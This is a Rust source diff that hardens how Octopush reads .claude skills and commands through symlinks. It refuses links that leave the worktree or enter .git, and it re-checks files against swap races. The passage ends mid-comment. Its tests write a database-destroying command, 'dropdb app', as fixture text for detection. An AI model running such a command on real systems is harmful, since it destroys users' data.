@@ -27,7 +27,7 @@
 
 use serde_json::{Map, Value};
 use sha2::{Digest, Sha256};
-use std::path::{Component, Path};
+use std::path::{Component, Path, PathBuf};
 
 /// Files bigger than this are not read.
 const MAX_FILE_BYTES: u64 = 1024 * 1024;
@@ -70,6 +70,10 @@ pub struct RepoSkillShell {
     pub skill: String,
     /// The command, as written (a fenced block's lines joined by newlines).
     pub command: String,
+    /// Where the file resolved under the worktree when a link inside it led
+    /// elsewhere (`.agents/skills/deploy/SKILL.md`, #1899). Not hashed.
+    #[serde(default, skip_serializing_if = "Option::is_none")]
+    pub from: Option<String>,
 }
 
 /// The project settings keys whose value Claude Code runs as a command, or
@@ -348,7 +352,8 @@ pub fn with_wont_load(
     skills: &[(String, String)],
     wont_load: Vec<String>,
 ) -> Option<RepoHooks> {
-    assemble(&Texts { settings: settings.to_string(), local: None, mcp: mcp.to_string(), skills: skills.to_vec(), wont_load })
+    let skills = skills.iter().map(|(name, text)| (name.clone(), text.clone(), None)).collect();
+    assemble(&Texts { settings: settings.to_string(), local: None, mcp: mcp.to_string(), skills, wont_load })
 }
 
 /// The texts Claude Code loads from a checkout, as [`assemble`] reads them.
@@ -357,8 +362,8 @@ struct Texts {
     /// `.claude/settings.local.json`, only when git tracks it.
     local: Option<String>,
     mcp: String,
-    /// `(skill name, file text)`, in the order to list them.
-    skills: Vec<(String, String)>,
+    /// `(skill name, file text, where a link led)`, in the order to list them.
+    skills: Vec<(String, String, Option<String>)>,
     wont_load: Vec<String>,
 }
 
@@ -377,8 +382,10 @@ fn assemble(texts: &Texts) -> Option<RepoHooks> {
     let skill_shells: Vec<RepoSkillShell> = texts
         .skills
         .iter()
-        .flat_map(|(skill, text)| {
-            parse_skill_shell(text).into_iter().map(|command| RepoSkillShell { skill: skill.clone(), command })
+        .flat_map(|(skill, text, from)| {
+            parse_skill_shell(text)
+                .into_iter()
+                .map(|command| RepoSkillShell { skill: skill.clone(), command, from: from.clone() })
         })
         .collect();
     let wont_load = texts.wont_load.clone();
@@ -409,63 +416,270 @@ fn read_small(path: &Path) -> String {
     }
 }
 
-/// The entries of `dir` in name order; nothing when it can't be read.
-fn sorted_entries(dir: &Path) -> Vec<std::fs::DirEntry> {
-    let Ok(rd) = std::fs::read_dir(dir) else { return Vec::new() };
-    let mut entries: Vec<_> = rd.filter_map(Result::ok).collect();
-    entries.sort_by_key(|e| e.file_name());
-    entries
+/// Why a link under `.claude` isn't followed (#1899), and what to do: `rel`
+/// is the link (`is_link`), or a path that goes through one.
+fn refused(rel: &str, is_link: bool, why: &str) -> Unreadable {
+    let what = if is_link { "is a link that" } else { "goes through a link that" };
+    format!("{rel} {what} {why}, so Octopush won't follow it: make it a relative link to a folder inside this repository")
 }
 
-/// `(name, path, text)` of each `.claude/skills/<name>/SKILL.md`, then of
-/// each `.claude/commands/**/<name>.md` (named by its path there, without
-/// `.md`); the path is the file's under the worktree. Symlinked folders under
-/// `commands` are not followed; each file is read as [`read_small`] does,
-/// and at most [`MAX_SKILL_FILES`] of them. Blocking.
-fn skill_texts(worktree: &Path) -> Vec<(String, String, String)> {
-    let claude = worktree.join(".claude");
-    let mut out = Vec::new();
-    for entry in sorted_entries(&claude.join("skills")) {
-        if out.len() >= MAX_SKILL_FILES {
-            return out;
+/// Where `path` (named `rel`) leads once every link on its way is resolved,
+/// when that stays inside the worktree whose resolved root is `root`
+/// (#1899): skill installers keep one copy under `.agents/skills` and link
+/// each agent's folder to it. `Ok(None)` when nothing is there (a link to
+/// nothing). Unreadable when the link points by an absolute path (another
+/// checkout of the repository has nothing there), loops, or leads outside
+/// `root` or into a `.git` folder. Blocking.
+fn inside(root: &Path, path: &Path, rel: &str) -> Result<Option<PathBuf>, Unreadable> {
+    let is_link = std::fs::symlink_metadata(path).is_ok_and(|m| m.file_type().is_symlink());
+    let refuse = |why: &str| refused(rel, is_link, why);
+    // Each hop of the link itself, so a relative one to an absolute one is refused too.
+    let mut at = path.to_path_buf();
+    let mut hops = 0;
+    while let Ok(target) = std::fs::read_link(&at) {
+        if target.is_absolute() {
+            return Err(refuse("points by an absolute path"));
         }
-        if entry.path().is_dir() {
-            let name = entry.file_name().to_string_lossy().into_owned();
-            let text = read_small(&entry.path().join("SKILL.md"));
-            out.push((name.clone(), format!(".claude/skills/{name}/SKILL.md"), text));
+        hops += 1;
+        if hops > MAX_LINKS {
+            return Err(refuse("loops"));
+        }
+        at = at.parent().map_or_else(|| target.clone(), |p| p.join(&target));
+    }
+    let real = match std::fs::canonicalize(path) {
+        Ok(real) => real,
+        Err(e) if e.raw_os_error() == Some(libc::ELOOP) => return Err(refuse("loops")),
+        Err(e) if matches!(e.kind(), std::io::ErrorKind::NotFound | std::io::ErrorKind::NotADirectory) => return Ok(None),
+        Err(e) => return Err(format!("{rel} can't be read ({e})")),
+    };
+    let Ok(within) = real.strip_prefix(root) else { return Err(refuse("leads outside this worktree")) };
+    if within.components().any(|c| crate::name_fold::fold(&c.as_os_str().to_string_lossy()) == ".git") {
+        return Err(refuse("leads into .git"));
+    }
+    Ok(Some(real))
+}
+
+/// [`strict_text`] for a skill or command file (#1899): resolved with
+/// [`inside`], opened without following a link swapped in since, read
+/// through that handle, then resolved again, which must still lead inside
+/// the worktree to the very file read, so a race can't swap in a file from
+/// outside it. The text and where it resolved; `None` when it isn't there.
+fn strict_text_inside(root: &Path, path: &Path, rel: &str) -> Result<Option<(String, PathBuf)>, Unreadable> {
+    use std::io::Read;
+    use std::os::unix::fs::{MetadataExt, OpenOptionsExt};
+    let Some(real) = inside(root, path, rel)? else { return Ok(None) };
+    #[cfg(test)]
+    tests::between_resolve_and_open(&real);
+    let changed = || format!("{rel} changed while Octopush read it, so it can't tell what it runs");
+    let file = match std::fs::OpenOptions::new().read(true).custom_flags(libc::O_NONBLOCK | libc::O_NOFOLLOW).open(&real) {
+        Ok(file) => file,
+        Err(e) if e.raw_os_error() == Some(libc::ELOOP) || e.kind() == std::io::ErrorKind::NotFound => return Err(changed()),
+        Err(e) => return Err(format!("{rel} can't be read ({e})")),
+    };
+    let meta = file.metadata().map_err(|e| format!("{rel} can't be read ({e})"))?;
+    if !meta.is_file() {
+        return Err(format!("{rel} isn't a file"));
+    }
+    let mut bytes = Vec::new();
+    file.take(MAX_FILE_BYTES + 1).read_to_end(&mut bytes).map_err(|e| format!("{rel} can't be read ({e})"))?;
+    // Still inside, and still the file that was read.
+    let again = inside(root, path, rel)?.ok_or_else(changed)?;
+    if !std::fs::metadata(&again).is_ok_and(|m| (m.dev(), m.ino()) == (meta.dev(), meta.ino())) {
+        return Err(changed());
+    }
+    if bytes.len() as u64 > MAX_FILE_BYTES {
+        return Err(format!("{rel} is over 1 MB"));
+    }
+    let text = String::from_utf8(bytes).map_err(|_| format!("{rel} isn't valid UTF-8"))?;
+    Ok(Some((text, again)))
+}
+
+/// One skill or command file as read.
+struct SkillFile {
+    /// The skill's folder name, or the command's path under
+    /// `.claude/commands` without `.md`.
+    name: String,
+    /// Its path under the worktree, as Claude Code names it.
+    path: String,
+    text: String,
+    /// Where it resolved under the worktree, when a link led elsewhere.
+    from: Option<String>,
+}
+
+/// An entry of a folder under `.claude`, its link resolved with [`inside`].
+struct Found {
+    real: PathBuf,
+    dir: bool,
+    file: bool,
+    linked: bool,
+}
+
+/// Reads `.claude/skills`, `.claude/commands` and `.claude/agents` of the
+/// worktree whose resolved root is `root`, following only the links
+/// [`inside`] allows (#1899). Strict ([`read_strict`]): what it can't read
+/// in full is [`Unreadable`]. Lenient ([`read`]): that entry is skipped or
+/// read as empty, and the walk stops at the caps. Blocking.
+struct Walk<'a> {
+    root: &'a Path,
+    strict: bool,
+}
+
+impl Walk<'_> {
+    /// `result`, or in a lenient walk `fallback` for what it can't read.
+    fn or<T>(&self, result: Result<T, Unreadable>, fallback: T) -> Result<T, Unreadable> {
+        match result {
+            Err(_) if !self.strict => Ok(fallback),
+            result => result,
         }
     }
-    fn walk(dir: &Path, prefix: &str, depth: usize, out: &mut Vec<(String, String, String)>) {
-        for entry in sorted_entries(dir) {
+
+    /// Past [`MAX_SKILL_FILES`]: unreadable in a strict walk, the end of a lenient one.
+    fn capped(&self) -> Result<(), Unreadable> {
+        self.or(Err(format!("there are more than {MAX_SKILL_FILES} skills and commands in .claude")), ())
+    }
+
+    /// The folder `rel` as it resolved, and its entries in name order: none
+    /// when it isn't there.
+    fn entries(&self, rel: &str) -> Result<(PathBuf, Vec<std::fs::DirEntry>), Unreadable> {
+        self.or(self.list(rel), (PathBuf::new(), Vec::new()))
+    }
+
+    fn list(&self, rel: &str) -> Result<(PathBuf, Vec<std::fs::DirEntry>), Unreadable> {
+        let Some(real) = inside(self.root, &self.root.join(rel.trim_end_matches('/')), rel)? else {
+            return Ok((PathBuf::new(), Vec::new()));
+        };
+        let rd = match std::fs::read_dir(&real) {
+            Ok(rd) => rd,
+            Err(e) if matches!(e.kind(), std::io::ErrorKind::NotFound | std::io::ErrorKind::NotADirectory) => {
+                return Ok((real, Vec::new()))
+            }
+            Err(e) => return Err(format!("{rel} can't be read ({e})")),
+        };
+        let mut entries = if self.strict {
+            rd.collect::<Result<Vec<_>, _>>().map_err(|e| format!("{rel} can't be read ({e})"))?
+        } else {
+            rd.filter_map(Result::ok).collect()
+        };
+        entries.sort_by_key(|e| e.file_name());
+        Ok((real, entries))
+    }
+
+    /// The folder entry `entry` (named `rel`), its link resolved: `None` for
+    /// a link to nothing, or (unless `reads_file`) to a file, never read.
+    fn entry(&self, entry: &std::fs::DirEntry, rel: &str, reads_file: bool) -> Result<Option<Found>, Unreadable> {
+        self.or(self.resolve(entry, rel, reads_file), None)
+    }
+
+    fn resolve(&self, entry: &std::fs::DirEntry, rel: &str, reads_file: bool) -> Result<Option<Found>, Unreadable> {
+        let kind = entry.file_type().map_err(|e| format!("{rel} can't be read ({e})"))?;
+        if !kind.is_symlink() {
+            return Ok(Some(Found { real: entry.path(), dir: kind.is_dir(), file: kind.is_file(), linked: false }));
+        }
+        if !reads_file && std::fs::metadata(entry.path()).is_ok_and(|m| !m.is_dir()) {
+            return Ok(None);
+        }
+        let Some(real) = inside(self.root, &entry.path(), rel)? else { return Ok(None) };
+        let meta = std::fs::metadata(&real).map_err(|e| format!("{rel} can't be read ({e})"))?;
+        Ok(Some(Found { real, dir: meta.is_dir(), file: meta.is_file(), linked: true }))
+    }
+
+    /// The text of the file `rel` (empty when it isn't there, or a lenient
+    /// walk can't read it), and where it resolved when a link led elsewhere.
+    fn text(&self, rel: &str) -> Result<(String, Option<String>), Unreadable> {
+        let path = self.root.join(rel);
+        let read = if self.strict {
+            strict_text_inside(self.root, &path, rel)
+        } else {
+            inside(self.root, &path, rel).map(|real| real.map(|real| (read_small(&real), real)))
+        };
+        let Some((text, real)) = self.or(read, None)? else { return Ok((String::new(), None)) };
+        let from = real.strip_prefix(self.root).ok().map(|p| p.to_string_lossy().into_owned()).filter(|from| from != rel);
+        Ok((text, from))
+    }
+
+    /// Each `.claude/skills/<name>/SKILL.md`, then each
+    /// `.claude/commands/**/<name>.md` (named by its path there, without
+    /// `.md`), at most [`MAX_SKILL_FILES`] of them; commands
+    /// [`MAX_COMMAND_DEPTH`] folders deep at most.
+    fn files(&self) -> Result<Vec<SkillFile>, Unreadable> {
+        let mut out = Vec::new();
+        for entry in self.entries(".claude/skills")?.1 {
+            let name = entry.file_name().to_string_lossy().into_owned();
+            let rel = format!(".claude/skills/{name}");
+            if !self.entry(&entry, &rel, false)?.is_some_and(|f| f.dir) {
+                continue;
+            }
             if out.len() >= MAX_SKILL_FILES {
-                return;
+                self.capped()?;
+                return Ok(out);
             }
+            let path = format!("{rel}/SKILL.md");
+            let (text, from) = self.text(&path)?;
+            out.push(SkillFile { name, path, text, from });
+        }
+        self.commands("", 0, &mut out)?;
+        Ok(out)
+    }
+
+    fn commands(&self, prefix: &str, depth: usize, out: &mut Vec<SkillFile>) -> Result<(), Unreadable> {
+        let (dir, entries) = self.entries(&format!(".claude/commands/{prefix}"))?;
+        for entry in entries {
             let name = entry.file_name().to_string_lossy().into_owned();
-            let Ok(kind) = entry.file_type() else { continue };
-            if kind.is_dir() {
-                if depth < MAX_COMMAND_DEPTH {
-                    walk(&entry.path(), &format!("{prefix}{name}/"), depth + 1, out);
+            let rel = format!(".claude/commands/{prefix}{name}");
+            let md = name.strip_suffix(".md").filter(|s| !s.is_empty()).map(str::to_string);
+            let Some(found) = self.entry(&entry, &rel, md.is_some())? else { continue };
+            if found.dir {
+                // A link to a folder that holds it would be walked forever.
+                if found.linked && dir.starts_with(&found.real) {
+                    self.or(Err(refused(&rel, true, "loops back to a folder that holds it")), ())?;
+                    continue;
                 }
-            } else if let Some(stem) = name.strip_suffix(".md").filter(|s| !s.is_empty()) {
-                out.push((format!("{prefix}{stem}"), format!(".claude/commands/{prefix}{name}"), read_small(&entry.path())));
+                if depth >= MAX_COMMAND_DEPTH {
+                    self.or(Err(format!("{rel} is more than {MAX_COMMAND_DEPTH} folders deep in .claude/commands")), ())?;
+                    continue;
+                }
+                self.commands(&format!("{prefix}{name}/"), depth + 1, out)?;
+            } else if let Some(stem) = md {
+                if out.len() >= MAX_SKILL_FILES {
+                    return self.capped();
+                }
+                let (text, from) = self.text(&rel)?;
+                out.push(SkillFile { name: format!("{prefix}{stem}"), path: rel, text, from });
             }
         }
+        Ok(())
     }
-    walk(&claude.join("commands"), "", 0, &mut out);
-    out
+
+    /// The paths under the worktree of its `.claude/agents/*.md` files whose
+    /// frontmatter Claude Code won't load, in name order; at most
+    /// [`MAX_SKILL_FILES`] files are read, as [`read_small`] does. They run
+    /// nothing: a strict walk fails only on a link it won't follow.
+    fn agents_wont_load(&self) -> Result<Vec<String>, Unreadable> {
+        let mut out = Vec::new();
+        let mut read = 0;
+        for entry in self.entries(".claude/agents")?.1 {
+            let name = entry.file_name().to_string_lossy().into_owned();
+            if !Path::new(&name).extension().is_some_and(|x| x == "md") {
+                continue;
+            }
+            let rel = format!(".claude/agents/{name}");
+            let Some(found) = self.entry(&entry, &rel, true)?.filter(|f| f.file) else { continue };
+            if read >= MAX_SKILL_FILES {
+                break;
+            }
+            read += 1;
+            if crate::skills::over_cli_frontmatter_limit(&read_small(&found.real)) {
+                out.push(rel);
+            }
+        }
+        Ok(out)
+    }
 }
 
-/// The paths under the worktree of its `.claude/agents/*.md` files whose
-/// frontmatter Claude Code won't load, in name order; at most
-/// [`MAX_SKILL_FILES`] files are read, as [`read_small`] does. Blocking.
-fn agents_wont_load(worktree: &Path) -> Vec<String> {
-    sorted_entries(&worktree.join(".claude").join("agents"))
-        .into_iter()
-        .filter(|e| e.path().extension().is_some_and(|x| x == "md") && e.path().is_file())
-        .take(MAX_SKILL_FILES)
-        .filter(|e| crate::skills::over_cli_frontmatter_limit(&read_small(&e.path())))
-        .map(|e| format!(".claude/agents/{}", e.file_name().to_string_lossy()))
-        .collect()
+/// The worktree's resolved root, which links must stay inside; itself when
+/// it can't be resolved (then nothing under it is there).
+fn resolved_root(worktree: &Path) -> PathBuf {
+    std::fs::canonicalize(worktree).unwrap_or_else(|_| worktree.to_path_buf())
 }
 
 /// Whether `.claude/settings.local.json` in the checkout at `worktree` came
@@ -519,13 +733,11 @@ fn tracks_local_settings(worktree: &Path) -> Result<bool, Unreadable> {
 /// anything and every file loads (or all are missing or malformed). Lenient:
 /// what it can't read reads as empty (see [`read_strict`]). Blocking.
 pub fn read(worktree: &Path) -> Option<RepoHooks> {
-    let files = skill_texts(worktree);
-    let mut wont_load: Vec<String> = files
-        .iter()
-        .filter(|(_, _, text)| crate::skills::over_cli_frontmatter_limit(text))
-        .map(|(_, path, _)| path.clone())
-        .collect();
-    wont_load.extend(agents_wont_load(worktree));
+    let root = resolved_root(worktree);
+    let walk = Walk { root: &root, strict: false };
+    let files = walk.files().unwrap_or_default();
+    let mut wont_load = wont_load_of(&files);
+    wont_load.extend(walk.agents_wont_load().unwrap_or_default());
     let local = tracks_local_settings(worktree)
         .unwrap_or(false)
         .then(|| read_small(&worktree.join(crate::agent_adapter::LOCAL_SETTINGS_FILE)));
@@ -533,9 +745,14 @@ pub fn read(worktree: &Path) -> Option<RepoHooks> {
         settings: read_small(&worktree.join(".claude").join("settings.json")),
         local,
         mcp: read_small(&worktree.join(".mcp.json")),
-        skills: files.into_iter().map(|(name, _, text)| (name, text)).collect(),
+        skills: files.into_iter().map(|f| (f.name, f.text, f.from)).collect(),
         wont_load,
     })
+}
+
+/// The paths of `files` whose frontmatter Claude Code won't load.
+fn wont_load_of(files: &[SkillFile]) -> Vec<String> {
+    files.iter().filter(|f| crate::skills::over_cli_frontmatter_limit(&f.text)).map(|f| f.path.clone()).collect()
 }
 
 /// [`read`] for a Routine's fire (#1620), which fails closed: [`Unreadable`]
@@ -545,9 +762,11 @@ pub fn read(worktree: &Path) -> Option<RepoHooks> {
 /// parse error, nesting too deep included); a skill or command file over
 /// that size or not UTF-8; more than [`MAX_SKILL_FILES`] skills and
 /// commands; a folder more than [`MAX_COMMAND_DEPTH`] deep in
-/// `.claude/commands`; a linked folder in `.claude/skills` or
-/// `.claude/commands` (none is followed); or not knowing whether git tracks
-/// `.claude/settings.local.json`. Blocking.
+/// `.claude/commands`; a link in `.claude/skills`, `.claude/commands` or
+/// `.claude/agents` that [`inside`] won't follow (one that stays inside the
+/// worktree is read through, #1899), or a skill or command file that
+/// changed while it was read ([`strict_text_inside`]); or not knowing
+/// whether git tracks `.claude/settings.local.json`. Blocking.
 pub fn read_strict(worktree: &Path) -> Result<Option<RepoHooks>, Unreadable> {
     read_strict_with(worktree, tracks_local_settings(worktree)?)
 }
@@ -557,18 +776,16 @@ fn read_strict_with(worktree: &Path, local_tracked: bool) -> Result<Option<RepoH
     let settings = strict_settings(worktree, ".claude/settings.json")?;
     let local = if local_tracked { Some(strict_settings(worktree, crate::agent_adapter::LOCAL_SETTINGS_FILE)?) } else { None };
     let mcp = strict_json(worktree, ".mcp.json")?;
-    let files = strict_skill_texts(worktree)?;
-    let mut wont_load: Vec<String> = files
-        .iter()
-        .filter(|(_, _, text)| crate::skills::over_cli_frontmatter_limit(text))
-        .map(|(_, path, _)| path.clone())
-        .collect();
-    wont_load.extend(agents_wont_load(worktree));
+    let root = resolved_root(worktree);
+    let walk = Walk { root: &root, strict: true };
+    let files = walk.files()?;
+    let mut wont_load = wont_load_of(&files);
+    wont_load.extend(walk.agents_wont_load()?);
     Ok(assemble(&Texts {
         settings,
         local,
         mcp,
-        skills: files.into_iter().map(|(name, _, text)| (name, text)).collect(),
+        skills: files.into_iter().map(|f| (f.name, f.text, f.from)).collect(),
         wont_load,
     }))
 }
@@ -625,83 +842,6 @@ fn strict_settings(worktree: &Path, rel: &str) -> Result<String, Unreadable> {
         }
     }
     Ok(text)
-}
-
-/// The entries of the folder `dir` (named `rel`) in name order: none when
-/// it isn't there, unreadable when it can't be listed.
-fn strict_entries(dir: &Path, rel: &str) -> Result<Vec<std::fs::DirEntry>, Unreadable> {
-    let rd = match std::fs::read_dir(dir) {
-        Ok(rd) => rd,
-        Err(e) if matches!(e.kind(), std::io::ErrorKind::NotFound | std::io::ErrorKind::NotADirectory) => {
-            return Ok(Vec::new())
-        }
-        Err(e) => return Err(format!("{rel} can't be read ({e})")),
-    };
-    let mut entries = rd.collect::<Result<Vec<_>, _>>().map_err(|e| format!("{rel} can't be read ({e})"))?;
-    entries.sort_by_key(|e| e.file_name());
-    Ok(entries)
-}
-
-/// Whether `entry` (named `rel`) is a folder. A link to one is unreadable:
-/// [`read_strict`] follows no linked folder. A link to a file, or to
-/// nothing, is not a folder.
-fn strict_is_dir(entry: &std::fs::DirEntry, rel: &str) -> Result<bool, Unreadable> {
-    let kind = entry.file_type().map_err(|e| format!("{rel} can't be read ({e})"))?;
-    if kind.is_symlink() {
-        return match std::fs::metadata(entry.path()) {
-            Ok(meta) if meta.is_dir() => Err(format!("{rel} is a linked folder")),
-            _ => Ok(false),
-        };
-    }
-    Ok(kind.is_dir())
-}
-
-/// [`skill_texts`], failing closed where it would stop or skip (see
-/// [`read_strict`]).
-fn strict_skill_texts(worktree: &Path) -> Result<Vec<(String, String, String)>, Unreadable> {
-    let too_many = || format!("there are more than {MAX_SKILL_FILES} skills and commands in .claude");
-    let claude = worktree.join(".claude");
-    let mut out = Vec::new();
-    for entry in strict_entries(&claude.join("skills"), ".claude/skills")? {
-        let name = entry.file_name().to_string_lossy().into_owned();
-        let rel = format!(".claude/skills/{name}");
-        if !strict_is_dir(&entry, &rel)? {
-            continue;
-        }
-        if out.len() >= MAX_SKILL_FILES {
-            return Err(too_many());
-        }
-        let file = format!("{rel}/SKILL.md");
-        let text = strict_text(&entry.path().join("SKILL.md"), &file)?.unwrap_or_default();
-        out.push((name, file, text));
-    }
-    fn walk(
-        dir: &Path,
-        prefix: &str,
-        depth: usize,
-        out: &mut Vec<(String, String, String)>,
-        too_many: &dyn Fn() -> String,
-    ) -> Result<(), Unreadable> {
-        for entry in strict_entries(dir, &format!(".claude/commands/{prefix}"))? {
-            let name = entry.file_name().to_string_lossy().into_owned();
-            let rel = format!(".claude/commands/{prefix}{name}");
-            if strict_is_dir(&entry, &rel)? {
-                if depth >= MAX_COMMAND_DEPTH {
-                    return Err(format!("{rel} is more than {MAX_COMMAND_DEPTH} folders deep in .claude/commands"));
-                }
-                walk(&entry.path(), &format!("{prefix}{name}/"), depth + 1, out, too_many)?;
-            } else if let Some(stem) = name.strip_suffix(".md").filter(|s| !s.is_empty()) {
-                if out.len() >= MAX_SKILL_FILES {
-                    return Err(too_many());
-                }
-                let text = strict_text(&entry.path(), &rel)?.unwrap_or_default();
-                out.push((format!("{prefix}{stem}"), rel, text));
-            }
-        }
-        Ok(())
-    }
-    walk(&claude.join("commands"), "", 0, &mut out, &too_many)?;
-    Ok(out)
 }
 
 /// Why [`read_at_commit`] can't tell what a commit runs without checking it
@@ -906,13 +1046,12 @@ pub fn read_at_commit(repo_path: &Path, base: &str) -> Result<Option<RepoHooks>,
         return Err(".claude is a link, so Octopush can't tell whether its settings.local.json came with the repository".into());
     }
     let too_many = || format!("there are more than {MAX_SKILL_FILES} skills and commands in .claude");
-    // As `strict_skill_texts` reads them: folders count, linked ones can't be read.
+    // As `Walk::files` reads them: folders count, linked ones too (#1899),
+    // read through the link inside the commit ([`object_at`]).
     let mut files = 0;
     for (name, kind) in folder_at(&repo, &tree, ".claude/skills")? {
-        match kind {
-            EntryKind::LinkedFolder => return Err(format!(".claude/skills/{name} is a linked folder")),
-            EntryKind::File => continue,
-            EntryKind::Folder => {}
+        if kind == EntryKind::File {
+            continue;
         }
         if files >= MAX_SKILL_FILES {
             return Err(too_many());
@@ -933,11 +1072,10 @@ pub fn read_at_commit(repo_path: &Path, base: &str) -> Result<Option<RepoHooks>,
         for (name, kind) in folder_at(repo, tree, dir)? {
             let path = format!("{dir}/{name}");
             match kind {
-                EntryKind::LinkedFolder => return Err(format!("{path} is a linked folder")),
-                EntryKind::Folder if depth >= MAX_COMMAND_DEPTH => {
+                EntryKind::Folder | EntryKind::LinkedFolder if depth >= MAX_COMMAND_DEPTH => {
                     return Err(format!("{path} is more than {MAX_COMMAND_DEPTH} folders deep in .claude/commands"));
                 }
-                EntryKind::Folder => commands(repo, tree, &path, depth + 1, out, files, too_many)?,
+                EntryKind::Folder | EntryKind::LinkedFolder => commands(repo, tree, &path, depth + 1, out, files, too_many)?,
                 EntryKind::File if name.strip_suffix(".md").is_some_and(|s| !s.is_empty()) => {
                     if *files >= MAX_SKILL_FILES {
                         return Err(too_many());
@@ -965,6 +1103,23 @@ pub fn read_at_commit(repo_path: &Path, base: &str) -> Result<Option<RepoHooks>,
 #[cfg(test)]
 mod tests {
     use super::*;
+    use std::os::unix::fs::symlink;
+
+    /// What a test does to the disk between a skill file's resolve and its
+    /// open ([`strict_text_inside`]), given where it resolved.
+    type Swap = Box<dyn Fn(&Path)>;
+
+    thread_local! {
+        static RACE: std::cell::RefCell<Option<Swap>> = const { std::cell::RefCell::new(None) };
+    }
+
+    pub(super) fn between_resolve_and_open(real: &Path) {
+        RACE.with(|race| {
+            if let Some(swap) = race.borrow().as_ref() {
+                swap(real);
+            }
+        });
+    }
 
     const SETTINGS: &str = r#"{
       "permissions": { "allow": ["Bash(npm test)"] },
@@ -1124,7 +1279,7 @@ mod tests {
         assert!(only.hooks.is_empty() && only.servers.is_empty());
         assert_eq!(
             only.skill_shells[0],
-            RepoSkillShell { skill: "deploy".into(), command: "git branch --show-current".into() }
+            RepoSkillShell { skill: "deploy".into(), command: "git branch --show-current".into(), from: None }
         );
         assert_eq!(only.skill_shells.len(), 3);
         // A repo without skill shell commands keeps the hash it had.
@@ -1358,7 +1513,7 @@ mod tests {
         files.push((b".claude/skills/zz/SKILL.md", FILE, b"!`git status`"));
         commit_files(&repo, "padded", &files);
         let preview = read_at_commit(tmp.path(), "padded").unwrap().expect("the skill is seen");
-        assert_eq!(preview.skill_shells, vec![RepoSkillShell { skill: "zz".into(), command: "git status".into() }]);
+        assert_eq!(preview.skill_shells, vec![RepoSkillShell { skill: "zz".into(), command: "git status".into(), from: None }]);
     }
 
     /// `rel` under `dir`, its folders made.
@@ -1543,8 +1698,8 @@ mod tests {
     }
 
     /// #1620 review B8–B10: where the lenient reader stops or skips, the
-    /// strict one can't read: past the skills cap, a linked folder in skills
-    /// or commands, a folder more than 8 deep in commands.
+    /// strict one can't read: past the skills cap, a link in skills or
+    /// commands it won't follow (#1899), a folder more than 8 deep in commands.
     #[test]
     fn strict_reader_fails_closed_where_the_reader_stops() {
         let tmp = tempfile::tempdir().unwrap();
@@ -1560,13 +1715,14 @@ mod tests {
             put(tmp.path(), "shared/SKILL.md", b"!`git status`");
             std::fs::create_dir_all(tmp.path().join(at).parent().unwrap()).unwrap();
             std::os::unix::fs::symlink(tmp.path().join("shared"), tmp.path().join(at)).unwrap();
-            assert_eq!(read_strict(tmp.path()), Err(format!("{at} is a linked folder")));
+            assert!(read_strict(tmp.path()).unwrap_err().starts_with(&format!("{at} is a link that points by an absolute path")));
+            assert_eq!(read(tmp.path()), None, "the launcher skips it");
         }
-        // A linked file is read through the link.
+        // A file linked inside the worktree is read through the link.
         let tmp = tempfile::tempdir().unwrap();
         put(tmp.path(), "shared/reset.md", b"!`dropdb app`");
         std::fs::create_dir_all(tmp.path().join(".claude/commands")).unwrap();
-        std::os::unix::fs::symlink(tmp.path().join("shared/reset.md"), tmp.path().join(".claude/commands/reset.md")).unwrap();
+        std::os::unix::fs::symlink("../../shared/reset.md", tmp.path().join(".claude/commands/reset.md")).unwrap();
         assert_eq!(read_strict(tmp.path()).unwrap().unwrap().skill_shells[0].command, "dropdb app");
 
         let tmp = tempfile::tempdir().unwrap();
@@ -1597,5 +1753,174 @@ mod tests {
         // They run nothing: the hash is the one an empty config has.
         assert_eq!(got.hash, with_wont_load("", "", &[], vec!["x".into()]).unwrap().hash);
         assert_eq!(with_wont_load("", "", &[], Vec::new()), None);
+    }
+
+    const UPSTASH: &[u8] = b"---\nname: upstash\n---\n!`npx upstash`";
+
+    /// #1899: skill installers keep one copy under `.agents` and link each
+    /// agent's folder to it. Relative links that stay inside the worktree
+    /// are read through, by both readers alike, and name where they led.
+    #[test]
+    fn follows_links_that_stay_inside_the_worktree() {
+        let tmp = tempfile::tempdir().unwrap();
+        let wt = tmp.path();
+        put(wt, ".agents/skills/upstash/SKILL.md", UPSTASH);
+        put(wt, ".agents/commands/db/reset.md", b"```!\ndropdb app\n```");
+        let over = format!("---\ndescription: {}\n---\nbody", "x".repeat(crate::skills::CLI_FRONTMATTER_MAX_BYTES));
+        put(wt, ".agents/agents/huge.md", over.as_bytes());
+        for dir in ["skills", "commands", "agents"] {
+            std::fs::create_dir_all(wt.join(".claude").join(dir)).unwrap();
+        }
+        symlink("../../.agents/skills/upstash", wt.join(".claude/skills/upstash")).unwrap();
+        // A link to a link, both relative and inside.
+        symlink("upstash", wt.join(".claude/skills/ratelimit")).unwrap();
+        symlink("../../.agents/commands/db", wt.join(".claude/commands/db")).unwrap();
+        symlink("../../.agents/agents/huge.md", wt.join(".claude/agents/huge.md")).unwrap();
+
+        let got = read_strict(wt).unwrap().expect("read through the links");
+        let shells: Vec<(&str, &str, Option<&str>)> =
+            got.skill_shells.iter().map(|s| (s.skill.as_str(), s.command.as_str(), s.from.as_deref())).collect();
+        assert_eq!(
+            shells,
+            [
+                ("ratelimit", "npx upstash", Some(".agents/skills/upstash/SKILL.md")),
+                ("upstash", "npx upstash", Some(".agents/skills/upstash/SKILL.md")),
+                ("db/reset", "dropdb app", Some(".agents/commands/db/reset.md")),
+            ]
+        );
+        assert_eq!(got.wont_load, [".claude/agents/huge.md"]);
+        assert_eq!(read(wt), Some(got.clone()), "the launcher reads the same");
+        // Where they led isn't hashed: the same commands, the same approval.
+        let texts = std::str::from_utf8(UPSTASH).unwrap().to_string();
+        let plain = vec![
+            ("ratelimit".to_string(), texts.clone()),
+            ("upstash".to_string(), texts),
+            ("db/reset".to_string(), "```!\ndropdb app\n```".to_string()),
+        ];
+        assert_eq!(got.hash, from_sources("", "", &plain).unwrap().hash);
+
+        // The whole folder linked.
+        let tmp = tempfile::tempdir().unwrap();
+        let wt = tmp.path();
+        put(wt, ".agents/skills/upstash/SKILL.md", UPSTASH);
+        std::fs::create_dir_all(wt.join(".claude")).unwrap();
+        symlink("../.agents/skills", wt.join(".claude/skills")).unwrap();
+        let got = read_strict(wt).unwrap().unwrap();
+        assert_eq!(got.skill_shells[0].from.as_deref(), Some(".agents/skills/upstash/SKILL.md"));
+        assert_eq!(read(wt), Some(got));
+    }
+
+    /// #1899: a link that leaves the worktree, a link to a link that does, an
+    /// absolute link (even to a folder inside), a link into `.git` and a loop
